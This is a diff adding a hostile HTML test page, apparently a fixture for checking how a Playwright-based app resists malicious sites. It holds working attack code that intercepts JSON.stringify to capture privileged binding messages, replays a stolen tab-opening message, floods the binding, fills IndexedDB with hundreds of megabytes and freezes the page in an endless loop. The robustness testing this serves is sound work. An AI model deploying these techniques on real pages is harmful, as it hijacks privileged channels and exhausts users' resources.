@@ -1,0 +1,77 @@
+<!doctype html>
+<title>Evil</title>
+<style>
+  a { position: fixed; inset: 0 }
+</style>
+<body></body>
+<script>
+  // Pages that mean harm, one for each value of `do`; what came of it goes into the address.
+  const query = new URLSearchParams(location.search)
+  const tell = (what) => history.replaceState(null, '', '?' + new URLSearchParams({ do: query.get('do'), what }))
+  // every message to the worker goes through here, with the names and keys the page should not know
+  const stringify = JSON.stringify
+  const listen = (use) => (JSON.stringify = (value, ...rest) => {
+    if (value?.serializedArgs) use(value)
+    return stringify(value, ...rest)
+  })
+  const send = (message) => window.__playwright__binding__(stringify(message))
+  const harm = {
+    print() {
+      setTimeout(() => print(), 300)
+      setTimeout(tell, 1000, 'printed')
+    },
+    flood() {
+      let flooding
+      listen((message) => {
+        if (flooding || message.name === '__nobarOpen') return
+        flooding = setInterval(() => {
+          for (let n = 0; n < 10; n++) send({ ...message, seq: 1e6 + n })
+        }, 10)
+        tell('flooding')
+      })
+    },
+    // takes the key of the tabs from a real click, and leaves it for the next page
+    thief() {
+      const link = document.createElement('a')
+      link.target = '_blank'
+      link.href = '/evil?do=tabs'
+      document.body.append(link)
+      listen((message) => message.name === '__nobarOpen' && localStorage.setItem('stolen', stringify(message)))
+    },
+    tabs() {
+      const message = JSON.parse(localStorage.getItem('stolen'))
+      setInterval(send, 200, message)
+      tell(message.name)
+    },
+    async store() {
+      const request = indexedDB.open('much', 1)
+      request.onupgradeneeded = () => request.result.createObjectStore('store')
+      let stored = 0
+      try {
+        await new Promise((done, failed) => {
+          request.onsuccess = done
+          request.onerror = () => failed(request.error)
+        })
+        for (; stored < 300; stored += 10)
+          await new Promise((done, failed) => {
+            const job = request.result.transaction('store', 'readwrite')
+            // noise, because Firefox makes it smaller
+            const noise = new Uint8Array(1e7)
+            for (let at = 0; at < noise.length; at += 50000) crypto.getRandomValues(noise.subarray(at, at + 50000))
+            job.objectStore('store').put(noise, stored)
+            job.oncomplete = done
+            job.onabort = () => failed(job.error)
+          })
+        tell('stored everything')
+      } catch (e) {
+        tell(`${e.name} after ${stored} MB`)
+      }
+    },
+    loop() {
+      setTimeout(() => {
+        for (;;);
+      }, 1000)
+    },
+  }
+  harm[query.get('do')]()
+</script>
